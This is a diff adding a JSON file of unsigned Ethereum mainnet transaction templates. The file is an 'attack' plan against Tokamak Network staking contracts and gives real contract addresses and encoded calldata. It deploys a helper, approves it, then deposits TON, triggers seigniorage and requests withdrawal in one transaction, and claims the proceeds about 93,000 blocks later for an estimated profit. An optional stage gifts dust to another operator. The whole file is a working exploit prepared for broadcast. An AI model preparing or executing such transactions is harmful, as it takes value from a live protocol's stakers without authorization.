@@ -1,0 +1,47 @@
+{
+  "notice": "UNSIGNED templates only. Keys never stored. Chain id 1 (Ethereum mainnet). GO maturity_gated: maturity ~12.92 days (93,046 blocks) after attack inclusion; net expected ~$28.68 at 2,500 TON/tokamak1 (conservative 1 gwei gas + 0.4% CEX trade + $4 fixed).",
+  "chain_id": 1,
+  "addresses": {
+    "TON": "0x2be5e8c109e2197D077D13A82dAead6a9b3433C5",
+    "WTON": "0xc4A11aaf6ea915Ed7Ac194161d2fC9384F15bff2",
+    "DepositManager": "0x0b58ca72b12F01FC05F8f252e226f3E2089BD00E",
+    "SeignManager": "0x0b55a0f463b6DEFb81c6063973763951712D0E5F",
+    "tokamak1": "0xf3B17FDB808c7d0Df9ACd24dA34700ce069007DF",
+    "TOT": "0x47e264ea9b229368aa90c331D3f4CBe0b4c0f01d"
+  },
+  "transactions": [
+    {
+      "stage": "deploy",
+      "description": "deploy JitHelper(layer2) via forge script STAGE=deploy (bytecode generated locally; no signed tx in file)",
+      "note": "Run broadcast/run.sh --broadcast with STAGE=deploy; record helper address from log"
+    },
+    {
+      "stage": "attack_tx1_approve",
+      "to": "0x2be5e8c109e2197D077D13A82dAead6a9b3433C5",
+      "value_wei": "0",
+      "data": "0x095ea7b3000000000000000000000000000000000000000000000000000000000000a11cffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff",
+      "note": "approve helper address (replaced with deployed helper) before attack"
+    },
+    {
+      "stage": "attack_tx2_attack",
+      "to": "0x000000000000000000000000000000000000a11c",
+      "value_wei": "0",
+      "data": "0x64dd891a0000000000000000000000000000000000000000000000878678326eac900000",
+      "note": "helper pulls 2,500 TON, wraps to WTON, deposit(tokamak1), updateSeigniorage(), requestWithdrawal(balance) atomically"
+    },
+    {
+      "stage": "claim",
+      "to": "0x000000000000000000000000000000000000a11c",
+      "value_wei": "0",
+      "data": "0x4e71d92d",
+      "note": "callable after withdrawableBlockNumber = attack block + 93,046; processes request and sends TON to caller"
+    },
+    {
+      "stage": "sibling_3610_operator_gift_optional",
+      "to": "0x0b58ca72b12F01FC05F8f252e226f3E2089BD00E",
+      "value_wei": "0",
+      "data": "0x8340f54900000000000000000000000036101b31e74c5e8f9a9cec378407bbb776287761000000000000000000000000cc2f386adca481a00d614d5aa77a30984f264a0700000000000000000000000000000000000000000000000000000000000f4240",
+      "note": "optional: only for 0x3610 (operator 1 raw unit below minimum); requires helper/wallet holding 1e6 raw WTON (wrap ~1e-21 WTON TON) and fine with gifting dust"
+    }
+  ]
+}
